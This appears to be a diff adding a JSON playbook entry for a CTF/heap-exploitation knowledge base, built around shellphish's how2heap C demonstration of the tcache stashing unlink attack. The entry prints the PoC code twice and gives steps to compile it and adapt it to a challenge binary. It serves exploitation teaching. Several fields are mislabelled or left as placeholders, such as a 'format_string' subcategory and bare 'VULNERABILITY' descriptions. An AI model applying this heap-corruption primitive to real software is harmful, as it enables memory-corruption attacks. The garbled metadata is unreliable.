@@ -1,0 +1,184 @@
+{
+  "id": "pwn-tech-how2heap-4ceca591df0b",
+  "technique_id": "TECH-FDF3D32F4AD661D3",
+  "name": "Tcache Stashing Unlink Attack — how2heap glibc 2.35",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "format_string",
+  "platform": "how2heap glibc 2.35",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc malloc",
+    "tcache",
+    "fastbin",
+    "unsorted bin",
+    "large bin"
+  ],
+  "description": "VULNERABILITY",
+  "concept": "VULNERABILITY",
+  "objective": "Understand and adapt the Tcache Stashing Unlink Attack — how2heap glibc 2.35 allocator technique.",
+  "prerequisites": [],
+  "indicators": [
+    "heap challenge",
+    "allocator metadata corruption",
+    "overlapping chunks",
+    "tcache/fastbin/unsorted bin manipulation"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Technique: Tcache Stashing Unlink Attack — how2heap glibc 2.35.",
+    "The glibc version determines which checks and metadata layouts apply."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "shellphish/how2heap",
+    "url": "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/tcache_stashing_unlink_attack.c",
+    "author": "shellphish",
+    "license": "see repository",
+    "path": "glibc_2.35/tcache_stashing_unlink_attack.c",
+    "commit": "0205b88e1da730f582de259f59638b10da4956e7",
+    "source_urls": [
+      "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/tcache_stashing_unlink_attack.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/tcache_stashing_unlink_attack.c"
+  ],
+  "source_repository": "shellphish/how2heap",
+  "author": "shellphish",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:29:54.237001+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+  "when": {
+    "signals": [
+      "heap",
+      "allocator",
+      "how2heap",
+      "pwn"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "VULNERABILITY",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo tcache_stashing_unlink_attack.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <assert.h>\n\nint main(){\n    unsigned long stack_var[0x10] = {0};\n    unsigned long *chunk_lis[0x10] = {0};\n    unsigned long *target;\n\n    setbuf(stdout, NULL);\n\n    printf(\"This file demonstrates the stashing unlink attack on tcache.\\n\\n\");\n    printf(\"This poc has been tested on both glibc-2.27, glibc-2.29 and glibc-2.31.\\n\\n\");\n    printf(\"This technique can be used when you are able to overwrite the victim->bk pointer. Besides, it's necessary to alloc a chunk with calloc at least once. Last not least, we need a writable address to bypass check in glibc\\n\\n\");\n    printf(\"The mechanism of putting smallbin into tcache in glibc gives us a chance to launch the attack.\\n\\n\");\n    printf(\"This technique allows us to write a libc addr to wherever we want and create a fake chunk wherever we need. In this case we'll create the chunk on the stack.\\n\\n\");\n\n    // stack_var emulate the fake_chunk we want to alloc to\n    printf(\"Stack_var emulates the fake chunk we want to alloc to.\\n\\n\");\n    printf(\"First let's write a writeable address to fake_chunk->bk to bypass bck->fd = bin in glibc. Here we choose the address of stack_var[2] as the fake bk. Later we can see *(fake_chunk->bk + 0x10) which is stack_var[4] will be a libc addr after attack.\\n\\n\");\n\n    stack_var[3] = (unsigned long)(&stack_var[2]);\n\n    printf(\"You can see the value of fake_chunk->bk is:%p\\n\\n\",(void*)stack_var[3]);\n    printf(\"Also, let's see the initial value of stack_var[4]:%p\\n\\n\",(void*)stack_var[4]);\n    printf(\"Now we alloc 9 chunks with malloc.\\n\\n\");\n\n    //now we malloc 9 chunks\n    for(int i = 0;i < 9;i++){\n        chunk_lis[i] = (unsigned long*)malloc(0x90);\n    }\n\n    //put 7 chunks into tcache\n    printf(\"Then we free 7 of them in order to put them into tcache. we also leave two non-contiguous chunks to be inserted in the unsorted bin , as contiguous chunks in the unsorted bin get consolidated on the first malloc that triggers the unsorted bin mechanism\\n\\n\");\n\n    //leave 0\n    free(chunk_lis[1]);\n    //leave 2\n    for(int i = 3;i < 9;i++){\n        free(chunk_lis[i]);\n    }\n\n    printf(\"As you can see, chunk1 & [chunk3,chunk8] are put into tcache bins while chunk0 and chunk2 will be put into unsorted bin.\\n\\n\");\n\n    //now they are put into unsorted bin\n    free(chunk_lis[0]);\n    free(chunk_lis[2]);\n\n    //convert into small bin\n    printf(\"Now we alloc a chunk larger than 0x90 to put chunk0 and chunk2 into small bin.\\n\\n\");\n\n    malloc(0xa0);// size > 0x90\n\n    //now 5 tcache bins\n    printf(\"Then we malloc two chunks to spare space for small bins. After that, we now have 5 tcache bins and 2 small bins\\n\\n\");\n\n    malloc(0x90);\n    malloc(0x90);\n\n    printf(\"Now we emulate a vulnerability that can overwrite the victim->bk pointer into fake_chunk addr: %p.\\n\\n\",(void*)stack_var);\n\n    //change victim->bck\n    /*VULNERABILITY*/\n    chunk_lis[2][1] = (unsigned long)stack_var;\n    /*VULNERABILITY*/\n\n    //trigger the attack\n    printf(\"Finally we alloc a 0x90 chunk with calloc to trigger the attack. The small bin preiously freed will be returned to user, the other one and the fake_chunk were linked into tcache bins.\\n\\n\");\n\n    calloc(1,0x90);\n\n    printf(\"Now our fake chunk has been put into tcache bin[0xa0] list. Its fd pointer now point to next free chunk: %p and the bck->fd has been changed into a libc addr: %p\\n\\n\",(void*)stack_var[2],(void*)stack_var[4]);\n\n    //malloc and return our fake chunk on stack\n    target = malloc(0x90);   \n\n    printf(\"As you can see, next malloc(0x90) will return the region our fake chunk: %p\\n\",(void*)target);\n\n    assert(target == &stack_var[2]);\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "VULNERABILITY",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo tcache_stashing_unlink_attack.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <assert.h>\n\nint main(){\n    unsigned long stack_var[0x10] = {0};\n    unsigned long *chunk_lis[0x10] = {0};\n    unsigned long *target;\n\n    setbuf(stdout, NULL);\n\n    printf(\"This file demonstrates the stashing unlink attack on tcache.\\n\\n\");\n    printf(\"This poc has been tested on both glibc-2.27, glibc-2.29 and glibc-2.31.\\n\\n\");\n    printf(\"This technique can be used when you are able to overwrite the victim->bk pointer. Besides, it's necessary to alloc a chunk with calloc at least once. Last not least, we need a writable address to bypass check in glibc\\n\\n\");\n    printf(\"The mechanism of putting smallbin into tcache in glibc gives us a chance to launch the attack.\\n\\n\");\n    printf(\"This technique allows us to write a libc addr to wherever we want and create a fake chunk wherever we need. In this case we'll create the chunk on the stack.\\n\\n\");\n\n    // stack_var emulate the fake_chunk we want to alloc to\n    printf(\"Stack_var emulates the fake chunk we want to alloc to.\\n\\n\");\n    printf(\"First let's write a writeable address to fake_chunk->bk to bypass bck->fd = bin in glibc. Here we choose the address of stack_var[2] as the fake bk. Later we can see *(fake_chunk->bk + 0x10) which is stack_var[4] will be a libc addr after attack.\\n\\n\");\n\n    stack_var[3] = (unsigned long)(&stack_var[2]);\n\n    printf(\"You can see the value of fake_chunk->bk is:%p\\n\\n\",(void*)stack_var[3]);\n    printf(\"Also, let's see the initial value of stack_var[4]:%p\\n\\n\",(void*)stack_var[4]);\n    printf(\"Now we alloc 9 chunks with malloc.\\n\\n\");\n\n    //now we malloc 9 chunks\n    for(int i = 0;i < 9;i++){\n        chunk_lis[i] = (unsigned long*)malloc(0x90);\n    }\n\n    //put 7 chunks into tcache\n    printf(\"Then we free 7 of them in order to put them into tcache. we also leave two non-contiguous chunks to be inserted in the unsorted bin , as contiguous chunks in the unsorted bin get consolidated on the first malloc that triggers the unsorted bin mechanism\\n\\n\");\n\n    //leave 0\n    free(chunk_lis[1]);\n    //leave 2\n    for(int i = 3;i < 9;i++){\n        free(chunk_lis[i]);\n    }\n\n    printf(\"As you can see, chunk1 & [chunk3,chunk8] are put into tcache bins while chunk0 and chunk2 will be put into unsorted bin.\\n\\n\");\n\n    //now they are put into unsorted bin\n    free(chunk_lis[0]);\n    free(chunk_lis[2]);\n\n    //convert into small bin\n    printf(\"Now we alloc a chunk larger than 0x90 to put chunk0 and chunk2 into small bin.\\n\\n\");\n\n    malloc(0xa0);// size > 0x90\n\n    //now 5 tcache bins\n    printf(\"Then we malloc two chunks to spare space for small bins. After that, we now have 5 tcache bins and 2 small bins\\n\\n\");\n\n    malloc(0x90);\n    malloc(0x90);\n\n    printf(\"Now we emulate a vulnerability that can overwrite the victim->bk pointer into fake_chunk addr: %p.\\n\\n\",(void*)stack_var);\n\n    //change victim->bck\n    /*VULNERABILITY*/\n    chunk_lis[2][1] = (unsigned long)stack_var;\n    /*VULNERABILITY*/\n\n    //trigger the attack\n    printf(\"Finally we alloc a 0x90 chunk with calloc to trigger the attack. The small bin preiously freed will be returned to user, the other one and the fake_chunk were linked into tcache bins.\\n\\n\");\n\n    calloc(1,0x90);\n\n    printf(\"Now our fake chunk has been put into tcache bin[0xa0] list. Its fd pointer now point to next free chunk: %p and the bck->fd has been changed into a libc addr: %p\\n\\n\",(void*)stack_var[2],(void*)stack_var[4]);\n\n    //malloc and return our fake chunk on stack\n    target = malloc(0x90);   \n\n    printf(\"As you can see, next malloc(0x90) will return the region our fake chunk: %p\\n\",(void*)target);\n\n    assert(target == &stack_var[2]);\n    return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "pwndbg",
+    "gef",
+    "pwntools",
+    "glibc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:29:54.237065+00:00",
+  "updated_at": "2026-11-27T17:38:38.539243+00:00"
+}
